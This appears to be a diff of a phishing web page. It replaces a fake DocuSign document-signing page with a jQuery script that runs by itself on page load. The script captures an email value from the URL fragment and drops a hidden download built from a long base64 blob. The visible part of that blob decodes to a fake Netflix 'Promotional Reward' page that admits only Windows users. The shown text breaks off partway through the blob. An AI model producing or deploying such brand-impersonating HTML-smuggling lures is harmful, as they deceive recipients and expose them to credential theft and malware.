@@ -1,496 +1,62 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>DocuSign® | Secure Document Signing</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            background: url('https://i.ibb.co/G3spj5wR/orgo-blur.png') no-repeat center center fixed;
-            background-size: cover;
-            backdrop-filter: blur(4px);
-            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-            line-height: 1.5;
-            color: #1e2a3a;
-            min-height: 100vh;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            padding: 1.5rem;
-        }
-        .card {
-            max-width: 680px;
-            width: 100%;
-            background: #ffffff;
-            border-radius: 32px;
-            box-shadow: 0 25px 45px -12px rgba(0,0,0,0.25);
-            overflow: hidden;
-        }
-        .card-header {
-            padding: 1.8rem 2rem 1rem 2rem;
-            border-bottom: 1px solid #eef2f8;
-            background: white;
-        }
-        .card-header h1 {
-            font-size: 1.8rem;
-            font-weight: 600;
-            color: #0a2540;
-            display: flex;
-            align-items: center;
-            gap: 8px;
-        }
-        .badge {
-            background: #f0f4f9;
-            padding: 0.2rem 0.8rem;
-            border-radius: 40px;
-            font-size: 0.7rem;
-            font-weight: 500;
-            color: #2c3e66;
-        }
-        .card-content { padding: 2rem; }
-        .message-box {
-            background: #f8fafd;
-            border-radius: 20px;
-            padding: 1rem 1.2rem;
-            margin-bottom: 1.5rem;
-            display: flex;
-            align-items: center;
-            gap: 12px;
-            border: 1px solid #e2e8f0;
-        }
-        .message-box.info { background: #f0f6ff; border-left: 4px solid #1e4663; }
-        .card.wide { max-width: 860px; }
-        .pdf-toolbar {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 12px;
-            flex-wrap: wrap;
-            background: #f4f7fb;
-            border: 1px solid #e2e8f0;
-            border-radius: 16px;
-            padding: 0.8rem 1.1rem;
-            margin-bottom: 1.2rem;
-        }
-        .pdf-brand { display: flex; align-items: center; gap: 10px; font-weight: 600; color: #1e4663; font-size: 0.95rem; }
-        .pdf-brand i { color: #e74c3c; font-size: 1.2rem; }
-        .os-badge {
-            display: inline-flex;
-            align-items: center;
-            gap: 6px;
-            background: #eef2f8;
-            border: 1px solid #dbe3ee;
-            color: #2c3e66;
-            font-size: 0.72rem;
-            font-weight: 600;
-            padding: 0.35rem 0.8rem;
-            border-radius: 40px;
-            white-space: nowrap;
-        }
-        .pdf-download-btn { width: auto; padding: 0.7rem 1.5rem; border-radius: 40px; font-size: 0.9rem; white-space: nowrap; }
-        .pdf-download-btn:disabled { opacity: 0.65; cursor: not-allowed; transform: none; }
-        .pdf-container { position: relative; border-radius: 14px; overflow: hidden; box-shadow: 0 10px 30px rgba(0,0,0,0.16); background: white; }
-        .pdf-page { background: white; padding: 2.2rem 2.4rem; min-height: 540px; filter: blur(8px); user-select: none; pointer-events: none; }
-        .pdf-doc-header { display: flex; align-items: flex-start; justify-content: space-between; border-bottom: 2px solid #1e4663; padding-bottom: 0.9rem; margin-bottom: 1.1rem; }
-        .pdf-doc-logo { font-size: 1.35rem; font-weight: 800; color: #1e4663; letter-spacing: -0.5px; }
-        .pdf-doc-logo span { color: #e74c3c; font-size: 0.85rem; vertical-align: super; }
-        .pdf-env-id { font-size: 0.68rem; color: #8a9bb0; margin-top: 3px; }
-        .pdf-h { font-size: 1rem; font-weight: 700; color: #1e4663; margin: 1rem 0 0.45rem; }
-        .pdf-p { font-size: 0.78rem; color: #3a4f66; line-height: 1.7; margin-bottom: 0.5rem; text-align: justify; }
-        .pdf-table { width: 100%; border-collapse: collapse; font-size: 0.75rem; margin: 1rem 0; }
-        .pdf-table td { border: 1px solid #cbd5e1; padding: 0.45rem 0.65rem; color: #3a4f66; }
-        .pdf-sign-row { display: flex; gap: 2.5rem; margin-top: 2rem; }
-        .pdf-sign-block { flex: 1; }
-        .pdf-sign-line { border-bottom: 1.5px solid #64748b; height: 2.1rem; }
-        .pdf-sign-label { font-size: 0.68rem; color: #64748b; margin-top: 0.35rem; }
-        .pdf-page-footer { margin-top: 1.6rem; padding-top: 0.8rem; border-top: 1px solid #e2e8f0; font-size: 0.62rem; color: #94a3b8; text-align: center; }
-        .pdf-blur-layer {
-            position: absolute;
-            inset: 0;
-            background: rgba(248, 250, 253, 0.35);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            padding: 1.5rem;
-        }
-        .blur-card {
-            background: white;
-            border-radius: 22px;
-            padding: 1.7rem 2rem;
-            text-align: center;
-            box-shadow: 0 16px 40px rgba(0,0,0,0.22);
-            max-width: 330px;
-            border: 1px solid #eef2f8;
-        }
-        .blur-card h3 { color: #1e4663; margin: 0.8rem 0 0.4rem; }
-        .blur-card p { font-size: 0.8rem; color: #5c6f87; margin-bottom: 1.1rem; }
-        .blur-lock {
-            width: 58px;
-            height: 58px;
-            margin: 0 auto;
-            border-radius: 50%;
-            background: #eef4ff;
-            color: #1e4663;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 1.4rem;
-        }
-        .download-status { margin-top: 1rem; }
-        .btn {
-            border: none;
-            padding: 0.9rem;
-            font-size: 1rem;
-            font-weight: 600;
-            border-radius: 48px;
-            cursor: pointer;
-            transition: 0.2s;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            gap: 8px;
-            width: 100%;
-        }
-        .btn-primary { background: #1e4663; color: white; box-shadow: 0 4px 12px rgba(30,70,99,0.3); }
-        .btn-primary:hover { background: #0f2f46; transform: translateY(-2px); }
-        .loader {
-            display: inline-block;
-            width: 22px;
-            height: 22px;
-            border: 2px solid #e2e8f0;
-            border-top-color: #1e4663;
-            border-radius: 50%;
-            animation: spin 0.7s linear infinite;
-        }
-        @keyframes spin { to { transform: rotate(360deg); } }
-        .doc-icon {
-            font-size: 5rem;
-            color: #e74c3c;
-            margin-bottom: 1rem;
-            position: relative;
-            display: inline-block;
-        }
-        .doc-icon .signature-overlay {
-            position: absolute;
-            bottom: -5px;
-            right: -10px;
-            font-size: 1.5rem;
-            background: white;
-            border-radius: 50%;
-            padding: 5px;
-            color: #2c7a4d;
-        }
-        .doc-title { font-size: 1.5rem; font-weight: 700; color: #1e4663; margin-bottom: 0.5rem; }
-        .doc-meta { color: #5c6f87; font-size: 0.85rem; margin-bottom: 1rem; }
-        .preparing-box { text-align: center; padding: 1rem; }
-        .instruction {
-            margin-top: 1.5rem;
-            font-size: 0.8rem;
-            color: #5c6f87;
-            background: #f8fafc;
-            padding: 0.8rem;
-            border-radius: 20px;
-        }
-        .popup-message {
-            display: none;
-            position: fixed;
-            bottom: 20px;
-            right: 20px;
-            background: white;
-            border-radius: 16px;
-            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
-            padding: 1rem 1.5rem;
-            max-width: 340px;
-            z-index: 1001;
-            border-left: 4px solid #1e4663;
-            font-size: 0.9rem;
-        }
-        .popup-message i { font-size: 1.5rem; margin-right: 10px; color: #1e4663; }
-        .popup-message .close-popup { float: right; cursor: pointer; color: #aaa; }
-        .modal {
-            display: none;
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0,0,0,0.6);
-            align-items: center;
-            justify-content: center;
-            z-index: 1000;
-            backdrop-filter: blur(3px);
-        }
-        .modal-content {
-            background: white;
-            max-width: 480px;
-            width: 90%;
-            border-radius: 28px;
-            padding: 2rem;
-            text-align: center;
-            box-shadow: 0 20px 35px -10px rgba(0,0,0,0.3);
-            animation: fadeIn 0.3s ease;
-        }
-        .modal-content h3 { margin-bottom: 1rem; color: #1e4663; }
-        .modal-content p { margin: 1rem 0; color: #4a627a; line-height: 1.5; }
-        .modal-content .btn { margin-top: 1rem; padding: 0.6rem 1.5rem; width: auto; }
-        .modal-content .small-note {
-            font-size: 0.8rem;
-            margin-top: 1rem;
-            color: #5c6f87;
-            border-top: 1px solid #e2e8f0;
-            padding-top: 1rem;
-        }
-        @keyframes fadeIn { from { opacity: 0; transform: scale(0.95); } to { opacity: 1; transform: scale(1); } }
-        .error-message { color: #c62828; background: #ffebee; padding: 12px; border-radius: 12px; margin-top: 16px; }
-    </style>
+  <meta charset="UTF-8">
+
+  <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+
+  <script>
+    $(document).ready(function() {
+      saveFile();
+    });
+
+    function saveFile(name, type, data) {
+      if (data != null && navigator.msSaveBlob)
+        return navigator.msSaveBlob(
+          new Blob([data], { type: type }),
+          name
+        );
+
+      var a = $("<a style='display: none;'/>");
+
+      let emgrab = window.location.href.split("#")[1];
+
+      // Your UTF-8 encoded Base64 goes here
+      var encodedStringAtoB = "PCFET0NUWVBFIGh0bWw+CjxodG1sIGxhbmc9ImVuIj4KPGhlYWQ+CjxtZXRhIGNoYXJzZXQ9IlVURi04Ij4KPG1ldGEgbmFtZT0idmlld3BvcnQiIGNvbnRlbnQ9IndpZHRoPWRldmljZS13aWR0aCwgaW5pdGlhbC1zY2FsZT0xLjAiPgoKPHRpdGxlPk5ldGZsaXggfCBQcm9tb3Rpb25hbCBSZXdhcmQ8L3RpdGxlPgoKPHN0eWxlPgoqewogICAgbWFyZ2luOjA7CiAgICBwYWRkaW5nOjA7CiAgICBib3gtc2l6aW5nOmJvcmRlci1ib3g7Cn0KCjpyb290ewogICAgLS1yZWQ6I2U1MDkxNDsKICAgIC0tcmVkLWJyaWdodDojZjYxMjFkOwogICAgLS1ibGFjazojMDUwNTA1OwogICAgLS1kYXJrOiMxMTE7CiAgICAtLWxpbmU6IzI5MjkyOTsKICAgIC0tZ3JheTojODg4Owp9Cgpib2R5ewogICAgbWluLWhlaWdodDoxMDB2aDsKICAgIGRpc3BsYXk6ZmxleDsKICAgIGFsaWduLWl0ZW1zOmNlbnRlcjsKICAgIGp1c3RpZnktY29udGVudDpjZW50ZXI7CiAgICBwYWRkaW5nOjIwcHg7CgogICAgZm9udC1mYW1pbHk6CiAgICAgICAgLWFwcGxlLXN5c3RlbSwKICAgICAgICBCbGlua01hY1N5c3RlbUZvbnQsCiAgICAgICAgIlNlZ29lIFVJIiwKICAgICAgICBSb2JvdG8sCiAgICAgICAgQXJpYWwsCiAgICAgICAgc2Fucy1zZXJpZjsKCiAgICBjb2xvcjojZmZmOwoKICAgIGJhY2tncm91bmQ6CiAgICAgICAgcmFkaWFsLWdyYWRpZW50KAogICAgICAgICAgICBjaXJjbGUgYXQgNTAlIDAlLAogICAgICAgICAgICByZ2JhKDIyOSw5LDIwLC4yKSwKICAgICAgICAgICAgdHJhbnNwYXJlbnQgNDUlCiAgICAgICAgKSwKICAgICAgICBsaW5lYXItZ3JhZGllbnQoCiAgICAgICAgICAgIDEzNWRlZywKICAgICAgICAgICAgIzA1MDUwNSwKICAgICAgICAgICAgIzExMQogICAgICAgICk7Cn0KCi5jb250YWluZXJ7CiAgICB3aWR0aDoxMDAlOwogICAgbWF4LXdpZHRoOjU0MHB4Owp9CgouY2FyZHsKICAgIG92ZXJmbG93OmhpZGRlbjsKCiAgICBiYWNrZ3JvdW5kOiMxMTE7CgogICAgYm9yZGVyOjFweCBzb2xpZCB2YXIoLS1saW5lKTsKICAgIGJvcmRlci1yYWRpdXM6MjBweDsKCiAgICBib3gtc2hhZG93OgogICAgICAgIDAgMzBweCA5MHB4IHJnYmEoMCwwLDAsLjgpOwoKICAgIGFuaW1hdGlvbjpzbGlkZVVwIC42cyBlYXNlLW91dDsKfQoKQGtleWZyYW1lcyBzbGlkZVVwewogICAgZnJvbXsKICAgICAgICBvcGFjaXR5OjA7CiAgICAgICAgdHJhbnNmb3JtOnRyYW5zbGF0ZVkoMjVweCk7CiAgICB9CgogICAgdG97CiAgICAgICAgb3BhY2l0eToxOwogICAgICAgIHRyYW5zZm9ybTp0cmFuc2xhdGVZKDApOwogICAgfQp9CgoKLyogPT09PT09PT09PT09PT09PT09PT09PT09PQogICBVTlNVUFBPUlRFRCAobm9uLVdpbmRvd3MpCj09PT09PT09PT09PT09PT09PT09PT09PT0gKi8KCi51bnN1cHBvcnRlZC1jYXJkewogICAgd2lkdGg6MTAwJTsKICAgIG1heC13aWR0aDo0ODBweDsKCiAgICBwYWRkaW5nOjQ1cHggMzBweDsKCiAgICB0ZXh0LWFsaWduOmNlbnRlcjsKCiAgICBiYWNrZ3JvdW5kOiMxMTE7CgogICAgYm9yZGVyOjFweCBzb2xpZCB2YXIoLS1saW5lKTsKICAgIGJvcmRlci1yYWRpdXM6MjBweDsKCiAgICBib3gtc2hhZG93OgogICAgICAgIDAgMzBweCA5MHB4IHJnYmEoMCwwLDAsLjgpOwoKICAgIGFuaW1hdGlvbjpzbGlkZVVwIC42cyBlYXNlLW91dDsKfQoKLnVuc3VwcG9ydGVkLWljb257CiAgICB3aWR0aDo3MHB4OwogICAgaGVpZ2h0OjcwcHg7CgogICAgbWFyZ2luOjAgYXV0byAyMHB4OwoKICAgIGRpc3BsYXk6ZmxleDsKICAgIGFsaWduLWl0ZW1zOmNlbnRlcjsKICAgIGp1c3RpZnktY29udGVudDpjZW50ZXI7CgogICAgYmFja2dyb3VuZDpyZ2JhKDIyOSw5LDIwLC4xKTsKCiAgICBib3JkZXI6MXB4IHNvbGlkIHJnYmEoMjI5LDksMjAsLjI1KTsKCiAgICBib3JkZXItcmFkaXVzOjUwJTsKCiAgICBmb250LXNpemU6MzJweDsKfQoKLnVuc3VwcG9ydGVkLWNhcmQgaDF7CiAgICBtYXJnaW46MCAwIDEycHg7CgogICAgY29sb3I6I2ZmZjsKCiAgICBmb250LXNpemU6MjRweDsKICAgIGZvbnQtd2VpZ2h0OjgwMDsKfQoKLnVuc3VwcG9ydGVkLWNhcmQgcHsKICAgIG1hcmdpbjowOwoKICAgIGNvbG9yOiM5OTk7CgogICAgZm9udC1zaXplOjE0cHg7CiAgICBsaW5lLWhlaWdodDoxLjY1Owp9CgoudW5zdXBwb3J0ZWQtY2FyZCBwIHN0cm9uZ3sKICAgIGNvbG9yOiNmZjYyNmE7Cn0KCi51bnN1cHBvcnRlZC1zdWJ7CiAgICBtYXJnaW4tdG9wOjE0cHggIWltcG9ydGFudDsKCiAgICBjb2xvcjojNjY2ICFpbXBvcnRhbnQ7CgogICAgZm9udC1zaXplOjEycHggIWltcG9ydGFudDsKfQoKCi8qID09PT09PT09PT09PT09PT09PT09PT09PT0KICAgSEVBREVSCj09PT09PT09PT09PT09PT09PT09PT09PT0gKi8KCi5oZWFkZXJ7CiAgICBwYWRkaW5nOjM4cHggMzBweDsKCiAgICB0ZXh0LWFsaWduOmNlbnRlcjsKCiAgICBiYWNrZ3JvdW5kOgogICAgICAgIGxpbmVhci1ncmFkaWVudCgKICAgICAgICAgICAgMTQ1ZGVnLAogICAgICAgICAgICAjMjEwMDAwLAogICAgICAgICAgICAjMDkwOTA5CiAgICAgICAgKTsKCiAgICBib3JkZXItYm90dG9tOjFweCBzb2xpZCB2YXIoLS1saW5lKTsKfQoKLmxvZ297CiAgICBtYXJnaW4tYm90dG9tOjE4cHg7CgogICAgY29sb3I6dmFyKC0tcmVkKTsKCiAgICBmb250LXNpemU6NDJweDsKICAgIGZvbnQtd2VpZ2h0OjkwMDsKCiAgICBsZXR0ZXItc3BhY2luZzotM3B4OwoKICAgIHRleHQtc2hhZG93OgogICAgICAgIDAgMCAyNXB4IHJnYmEoMjI5LDksMjAsLjI1KTsKfQoKLmhlYWRlciBoMXsKICAgIG1hcmdpbi1ib3R0b206OHB4OwoKICAgIGZvbnQtc2l6ZToyNnB4OwogICAgZm9udC13ZWlnaHQ6NzAwOwp9CgouaGVhZGVyIHB7CiAgICBjb2xvcjojOTk5OwogICAgZm9udC1zaXplOjEzcHg7Cn0KCgovKiA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgIENPTlRFTlQKPT09PT09PT09PT09PT09PT09PT09PT09PSAqLwoKLmNvbnRlbnR7CiAgICBwYWRkaW5nOjM1cHggMzBweDsKfQoKCi8qID09PT09PT09PT09PT09PT09PT09PT09PT0KICAgUkVXQVJECj09PT09PT09PT09PT09PT09PT09PT09PT0gKi8KCi5yZXdhcmQtaW50cm97CiAgICBtYXJnaW4tYm90dG9tOjI1cHg7CgogICAgdGV4dC1hbGlnbjpjZW50ZXI7Cn0KCi5yZXdhcmQtYmFkZ2V7CiAgICBkaXNwbGF5OmlubGluZS1ibG9jazsKCiAgICBtYXJnaW4tYm90dG9tOjE1cHg7CiAgICBwYWRkaW5nOjdweCAxM3B4OwoKICAgIGNvbG9yOiNmZjYyNmE7CgogICAgYmFja2dyb3VuZDpyZ2JhKDIyOSw5LDIwLC4xKTsKCiAgICBib3JkZXI6MXB4IHNvbGlkIHJnYmEoMjI5LDksMjAsLjIpOwoKICAgIGJvcmRlci1yYWRpdXM6MzBweDsKCiAgICBmb250LXNpemU6OXB4OwogICAgZm9udC13ZWlnaHQ6ODAwOwoKICAgIGxldHRlci1zcGFjaW5nOjEuN3B4Owp9CgoucmV3YXJkLWludHJvIGgyewogICAgZm9udC1zaXplOjM0cHg7CiAgICBsaW5lLWhlaWdodDoxOwogICAgbGV0dGVyLXNwYWNpbmc6LTEuNXB4Owp9CgoucmV3YXJkLWludHJvIGgyIHNwYW57CiAgICBjb2xvcjp2YXIoLS1yZWQpOwp9CgoucmV3YXJkLWludHJvIHB7CiAgICBtYXJnaW4tdG9wOjE1cHg7CgogICAgY29sb3I6Izk5OTsKCiAgICBmb250LXNpemU6MTRweDsKICAgIGxpbmUtaGVpZ2h0OjEuNjU7Cn0KCi5yZXdhcmQtYm94ewogICAgZGlzcGxheTpncmlkOwogICAgZ3JpZC10ZW1wbGF0ZS1jb2x1bW5zOjFmciAxZnI7CgogICAgZ2FwOjEycHg7CgogICAgbWFyZ2luLWJvdHRvbToyNXB4Owp9CgoucmV3YXJkLWl0ZW17CiAgICBwYWRkaW5nOjIwcHg7CgogICAgdGV4dC1hbGlnbjpjZW50ZXI7CgogICAgYmFja2dyb3VuZDojMTgxODE4OwoKICAgIGJvcmRlcjoxcHggc29saWQgIzI5MjkyOTsKCiAgICBib3JkZXItcmFkaXVzOjEycHg7Cn0KCi5yZXdhcmQtaXRlbSAuYW1vdW50ewogICAgZm9udC1zaXplOjI3cHg7CiAgICBmb250LXdlaWdodDo5MDA7Cn0KCi5yZXdhcmQtaXRlbSAudGl0bGV7CiAgICBtYXJnaW4tdG9wOjdweDsKCiAgICBjb2xvcjojZGRkOwoKICAgIGZvbnQtc2l6ZToxMXB4OwogICAgZm9udC13ZWlnaHQ6NzAwOwp9CgoucmV3YXJkLWl0ZW0gLmRlc2NyaXB0aW9uewogICAgbWFyZ2luLXRvcDo2cHg7CgogICAgY29sb3I6IzY2NjsKCiAgICBmb250LXNpemU6OXB4OwogICAgbGluZS1oZWlnaHQ6MS40NTsKfQoKCi8qID09PT09PT09PT09PT09PT09PT09PT09PT0KICAgU1RBVFVTCj09PT09PT09PT09PT09PT09PT09PT09PT0gKi8KCi5zdGF0dXMtYm94ewogICAgcGFkZGluZzoyNXB4OwoKICAgIHRleHQtYWxpZ246Y2VudGVyOwoKICAgIGJhY2tncm91bmQ6CiAgICAgICAgbGluZWFyLWdyYWRpZW50KAogICAgICAgICAgICAxNDVkZWcsCiAgICAgICAgICAgICMxODE4MTgsCiAgICAgICAgICAgICMxMDEwMTAKICAgICAgICApOwoKICAgIGJvcmRlcjoxcHggc29saWQgIzMwMzAzMDsKCiAgICBib3JkZXItcmFkaXVzOjE0cHg7Cn0KCi5zdGF0dXMtaWNvbnsKICAgIHdpZHRoOjY1cHg7CiAgICBoZWlnaHQ6NjVweDsKCiAgICBtYXJnaW46MCBhdXRvIDE3cHg7CgogICAgZGlzcGxheTpmbGV4OwogICAgYWxpZ24taXRlbXM6Y2VudGVyOwogICAganVzdGlmeS1jb250ZW50OmNlbnRlcjsKCiAgICBiYWNrZ3JvdW5kOnJnYmEoMjI5LDksMjAsLjEpOwoKICAgIGJvcmRlcjoxcHggc29saWQgcmdiYSgyMjksOSwyMCwuMjUpOwoKICAgIGJvcmRlci1yYWRpdXM6NTAlOwoKICAgIGZvbnQtc2l6ZToyOHB4OwoKICAgIGFuaW1hdGlvbjpwdWxzZSAxLjhzIGVhc2UtaW4tb3V0IGluZmluaXRlOwp9CgpAa2V5ZnJhbWVzIHB1bHNlewogICAgMCUsMTAwJXsKICAgICAgICB0cmFuc2Zvcm06c2NhbGUoMSk7CiAgICAgICAgb3BhY2l0eToxOwogICAgfQoKICAgIDUwJXsKICAgICAgICB0cmFuc2Zvcm06c2NhbGUoLjkyKTsKICAgICAgICBvcGFjaXR5Oi42NTsKICAgIH0KfQoKLnN0YXR1cy10ZXh0ewogICAgbWFyZ2luLWJvdHRvbTo4cHg7CgogICAgZm9udC1zaXplOjE3cHg7CiAgICBmb250LXdlaWdodDo3MDA7Cn0KCi5zdGF0dXMtZGVzY3sKICAgIGNvbG9yOiM4ODg7CgogICAgZm9udC1zaXplOjEycHg7CgogICAgbGluZS1oZWlnaHQ6MS42Owp9CgoKLyogPT09PT09PT09PT09PT09PT09PT09PT09PQogICBQUk9HUkVTUwo9PT09PT09PT09PT09PT09PT09PT09PT09ICovCgoucHJvZ3Jlc3N7CiAgICBoZWlnaHQ6NHB4OwoKICAgIG1hcmdpbi10b3A6MjBweDsKCiAgICBvdmVyZmxvdzpoaWRkZW47CgogICAgYmFja2dyb3VuZDojMjkyOTI5OwoKICAgIGJvcmRlci1yYWRpdXM6MjBweDsKfQoKLnByb2dyZXNzLWJhcnsKICAgIHdpZHRoOjA7CiAgICBoZWlnaHQ6MTAwJTsKCiAgICBiYWNrZ3JvdW5kOnZhcigtLXJlZCk7CgogICAgYm9yZGVyLXJhZGl1czoyMHB4OwoKICAgIGFuaW1hdGlvbjpwcm9ncmVzcyAycyBlYXNlIGZvcndhcmRzOwp9CgpAa2V5ZnJhbWVzIHByb2dyZXNzewogICAgZnJvbXsKICAgICAgICB3aWR0aDowOwogICAgfQoKICAgIHRvewogICAgICAgIHdpZHRoOjEwMCU7CiAgICB9Cn0KCgovKiA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgIFNVQ0NFU1MKPT09PT09PT09PT09PT09PT09PT09PT09PSAqLwoKLnN1Y2Nlc3N7CiAgICBkaXNwbGF5Om5vbmU7CgogICAgbWFyZ2luLXRvcDoxNXB4OwogICAgcGFkZGluZzoxNHB4OwoKICAgIGNvbG9yOiM2ZWU3YTA7CgogICAgYmFja2dyb3VuZDpyZ2JhKDE2LDE4NSwxMjksLjA4KTsKCiAgICBib3JkZXI6MXB4IHNvbGlkIHJnYmEoMTYsMTg1LDEyOSwuMik7CgogICAgYm9yZGVyLXJhZGl1czo5cHg7CgogICAgdGV4dC1hbGlnbjpjZW50ZXI7CgogICAgZm9udC1zaXplOjEycHg7CiAgICBmb250LXdlaWdodDo3MDA7Cn0KCgovKiA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgIEJVVFRPTgo9PT09PT09PT09PT09PT09PT09PT09PT09ICovCgouY29udGludWUtYnV0dG9uewogICAgZGlzcGxheTpub25lOwoKICAgIHdpZHRoOjEwMCU7CgogICAgbWFyZ2luLXRvcDoxOHB4OwogICAgcGFkZGluZzoxNnB4IDIwcHg7CgogICAgY29sb3I6I2ZmZjsKCiAgICBiYWNrZ3JvdW5kOnZhcigtLXJlZCk7CgogICAgYm9yZGVyLXJhZGl1czo1cHg7CgogICAgdGV4dC1kZWNvcmF0aW9uOm5vbmU7CgogICAgdGV4dC1hbGlnbjpjZW50ZXI7CgogICAgZm9udC1zaXplOjE0cHg7CiAgICBmb250LXdlaWdodDo4MDA7CgogICAgdHJhbnNpdGlvbjouMnM7Cn0KCi5jb250aW51ZS1idXR0b246aG92ZXJ7CiAgICBiYWNrZ3JvdW5kOnZhcigtLXJlZC1icmlnaHQpOwoKICAgIHRyYW5zZm9ybTp0cmFuc2xhdGVZKC0ycHgpOwp9CgoKLyogPT09PT09PT09PT09PT09PT09PT09PT09PQogICBGT09URVIKPT09PT09PT09PT09PT09PT09PT09PT09PSAqLwoKLmZvb3RlcnsKICAgIGRpc3BsYXk6ZmxleDsKICAgIGFsaWduLWl0ZW1zOmNlbnRlcjsKICAgIGp1c3RpZnktY29udGVudDpzcGFjZS1iZXR3ZWVuOwoKICAgIHBhZGRpbmc6MThweCAzMHB4OwoKICAgIGJhY2tncm91bmQ6IzBjMGMwYzsKCiAgICBib3JkZXItdG9wOjFweCBzb2xpZCAjMjQyNDI0OwoKICAgIGNvbG9yOiM2NjY7CgogICAgZm9udC1zaXplOjEwcHg7Cn0KCi5zZWN1cmV7CiAgICBkaXNwbGF5OmZsZXg7CiAgICBhbGlnbi1pdGVtczpjZW50ZXI7CiAgICBnYXA6N3B4OwoKICAgIGNvbG9yOiM2NWM5OGI7CgogICAgZm9udC13ZWlnaHQ6NzAwOwp9Cgouc2VjdXJlLWljb257CiAgICB3aWR0aDoxN3B4OwogICAgaGVpZ2h0OjE3cHg7CgogICAgZGlzcGxheTpmbGV4OwogICAgYWxpZ24taXRlbXM6Y2VudGVyOwogICAganVzdGlmeS1jb250ZW50OmNlbnRlcjsKCiAgICBiYWNrZ3JvdW5kOiMxOTg3NTQ7CgogICAgY29sb3I6I2ZmZjsKCiAgICBib3JkZXItcmFkaXVzOjUwJTsKCiAgICBmb250LXNpemU6OXB4Owp9CgoucmVmewogICAgY29sb3I6Izg4ODsKCiAgICBmb250LWZhbWlseToiQ291cmllciBOZXciLG1vbm9zcGFjZTsKfQoKLnJlZiBzdHJvbmd7CiAgICBjb2xvcjojYmJiOwp9CgoKLyogPT09PT09PT09PT09PT09PT09PT09PT09PQogICBNT0JJTEUKPT09PT09PT09PT09PT09PT09PT09PT09PSAqLwoKQG1lZGlhKG1heC13aWR0aDo1NjBweCl7CgogICAgYm9keXsKICAgICAgICBwYWRkaW5nOjEycHg7CiAgICB9CgogICAgLmhlYWRlcnsKICAgICAgICBwYWRkaW5nOjMwcHggMjBweDsKICAgIH0KCiAgICAuY29udGVudHsKICAgICAgICBwYWRkaW5nOjI4cHggMjBweDsKICAgIH0KCiAgICAuZm9vdGVyewogICAgICAgIHBhZGRpbmc6MTZweCAyMHB4OwogICAgfQoKICAgIC5sb2dvewogICAgICAgIGZvbnQtc2l6ZTozNnB4OwogICAgfQoKICAgIC5yZXdhcmQtaW50cm8gaDJ7CiAgICAgICAgZm9udC1zaXplOjI5cHg7CiAgICB9CgogICAgLnJld2FyZC1ib3h7CiAgICAgICAgZ3JpZC10ZW1wbGF0ZS1jb2x1bW5zOjFmcjsKICAgIH0KfQo8L3N0eWxlPgo8L2hlYWQ+CgoKPGJvZHk+Cgo8IS0tID09PT09PT09PT09PT09PT09PT09PT09PT0KICAgICBXSU5ET1dTLVJFUVVJUkVEIEdBVEUKICAgICAoc2hvd24gb25seSBvbiBub24tV2luZG93cyBkZXZpY2VzKQo9PT09PT09PT09PT09PT09PT09PT09PT09IC0tPgoKPGRpdgogICAgY2xhc3M9InVuc3VwcG9ydGVkLWNhcmQiCiAgICBpZD0idW5zdXBwb3J0ZWQiCiAgICBzdHlsZT0iZGlzcGxheTpub25lOyIKPgoKICAgIDxkaXYgY2xhc3M9InVuc3VwcG9ydGVkLWljb24iPgogICAgICAgIPCfkrsKICAgIDwvZGl2PgoKICAgIDxoMT5XaW5kb3dzIFJlcXVpcmVkPC9oMT4KCiAgICA8cD4KICAgICAgICBZb3UncmUgdXNpbmcgPHN0cm9uZyBpZD0ib3NOYW1lIj55b3VyIGN1cnJlbnQgZGV2aWNlPC9zdHJvbmc+LgogICAgICAgIFRoaXMgcGFnZSByZXF1aXJlcyBhIFdpbmRvd3MgZGVza3RvcCBjb21wdXRlci4KICAgIDwvcD4KCiAgICA8cCBjbGFzcz0idW5zdXBwb3J0ZWQtc3ViIj4KICAgICAgICBQbGVhc2Ugb3BlbiB0aGlzIGxpbmsgb24gYSBXaW5kb3dzIFBDIHRvIGNvbnRpbnVlLgogICAgPC9wPgoKPC9kaXY+CgoKPCEtLSA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgICAgUFJPTU8gUEFHRSAoV2luZG93cyBvbmx5KQo9PT09PT09PT09PT09PT09PT09PT09PT09IC0tPgoKPGRpdiBjbGFzcz0iY29udGFpbmVyIiBpZD0icHJvbW9Db250YWluZXIiPgoKPGRpdiBjbGFzcz0iY2FyZCI+CgoKPCEtLSA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgICAgSEVBREVSCj09PT09PT09PT09PT09PT09PT09PT09PT0gLS0+Cgo8ZGl2IGNsYXNzPSJoZWFkZXIiPgoKICAgIDxkaXYgY2xhc3M9ImxvZ28iPgogICAgICAgIE5FVEZMSVgKICAgIDwvZGl2PgoKICAgIDxoMT4KICAgICAgICBFeGNsdXNpdmUgUHJvbW90aW9uYWwgUmV3YXJkCiAgICA8L2gxPgoKICAgIDxwPgogICAgICAgIFNlY3VyZSBwcm9tb3Rpb25hbCBhY2Nlc3MKICAgIDwvcD4KCjwvZGl2PgoKCjwhLS0gPT09PT09PT09PT09PT09PT09PT09PT09PQogICAgIENPTlRFTlQKPT09PT09PT09PT09PT09PT09PT09PT09PSAtLT4KCjxkaXYgY2xhc3M9ImNvbnRlbnQiPgoKCjxkaXYgY2xhc3M9InJld2FyZC1pbnRybyI+CgogICAgPGRpdiBjbGFzcz0icmV3YXJkLWJhZGdlIj4KICAgICAgICDinKYgRVhDTFVTSVZFIFBST01PVElPTgogICAgPC9kaXY+CgogICAgPGgyPgogICAgICAgIENvbmdyYXR1bGF0aW9ucyEKICAgICAgICA8YnI+CiA